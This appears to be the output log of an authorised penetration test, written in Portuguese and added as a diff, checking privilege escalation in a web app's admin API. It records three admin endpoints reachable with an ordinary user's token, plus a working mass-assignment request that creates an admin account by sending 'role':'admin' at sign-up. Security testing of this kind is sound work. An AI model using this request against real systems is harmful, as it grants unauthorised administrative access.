@@ -1,0 +1,41 @@
+==============================================================================
+TAREFA 6 - PTES Privilege Escalation Testing - Admin Section
+==============================================================================
+[setup] Usuario comum: ptes_pe_1795721850@test.local (HTTP 201, role inicial='customer')
+[setup] Token obtido; id do usuario comum = 28, role = 'customer'
+
+------------------------------------------------------------------------------
+(1) ACESSO DIRETO A ENDPOINTS ADMINISTRATIVOS (token de usuario comum)
+------------------------------------------------------------------------------
+  [!] GET /rest/admin/application-configuration          HTTP 200 -> LIBERADO para nao-admin
+  [!] GET /api/Users/                                    HTTP 200 -> LIBERADO para nao-admin
+  [!] GET /api/Users/1                                   HTTP 200 -> LIBERADO para nao-admin
+
+------------------------------------------------------------------------------
+(2) MASS ASSIGNMENT de privilegio (campos extras em escrita)
+------------------------------------------------------------------------------
+  (2a) POST /api/Users/ com "role":"admin"  -> HTTP 201, role resultante='admin'
+       [!] ACEITO: conta ptes_massadm_1795721850@test.local criada diretamente como ADMIN.
+       [!] login como admin OK; GET /api/Users/ -> HTTP 200 (acesso admin confirmado).
+  (2b) PUT /api/Users/28 com {'role': 'admin'} -> HTTP 401; role apos = 'customer'
+       [ok] rejeitado: privilegio NAO foi elevado por este campo.
+  (2b) PUT /api/Users/28 com {'isAdmin': True} -> HTTP 401; role apos = 'customer'
+       [ok] rejeitado: privilegio NAO foi elevado por este campo.
+
+==============================================================================
+RELATORIO (PTES) - vetores de escalonamento ACEITOS pela API
+==============================================================================
+  (1) Acesso direto a endpoints admin como usuario comum: 3 aceito(s)
+        - /rest/admin/application-configuration
+        - /api/Users/
+        - /api/Users/1
+  (2) Mass assignment de privilegio: 1 aceito(s)
+        - POST /api/Users/ {role:admin}
+
+CONCLUSAO (PTES):
+  Escalonamento de privilegio CONFIRMADO. Um usuario comum acessa funcoes
+  administrativas diretamente via REST e consegue criar uma conta com papel
+  'admin' por mass assignment na criacao (campo 'role' honrado pela API).
+  Observacao: a elevacao do proprio papel via PUT de perfil foi rejeitada,
+  mas o vetor de criacao ja basta para obter privilegio administrativo.
+  Veredito experimental: VERDADEIRO POSITIVO.
